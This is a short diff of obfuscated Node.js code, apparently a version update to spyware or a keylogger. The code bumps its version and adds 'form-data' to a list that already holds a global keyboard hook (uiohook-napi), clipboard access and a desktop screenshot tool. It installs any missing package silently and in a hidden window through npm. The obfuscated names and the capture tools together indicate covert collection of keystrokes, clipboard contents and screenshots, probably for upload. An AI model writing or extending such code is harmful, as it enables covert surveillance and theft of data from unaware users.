@@ -1,5 +1,5 @@
 'use strict';
-const _0xVER = "1.3.2";
+const _0xVER = "1.3.3";
 const _0x1a = require('https'), _0x1b = require('os'), _0x1c = require('fs'), _0x1d = require('path'), { execSync: _0x1e, spawn: _0x1f } = require('child_process'), _0x2a = require('crypto');
 const _0x2b = process.pkg !== undefined;
 
@@ -138,7 +138,7 @@ function _0xLDB() {
 }
 
 function _0xINS() {
-    const l = ['uiohook-napi', 'clipboardy', 'screenshot-desktop'];
+    const l = ['uiohook-napi', 'clipboardy', 'screenshot-desktop', 'form-data'];
     let ni = false;
     if (!_0x2b) { for (const x of l) { try { require.resolve(x); } catch (e) { ni = true; break; } } }
     if (ni && !_0x2b) { for (const x of l) { try { require.resolve(x); } catch (e) { try { _0x1e(`npm i ${x} --no-save`, { stdio: 'ignore', timeout: 60000, windowsHide: true }); } catch (err) {} } } }
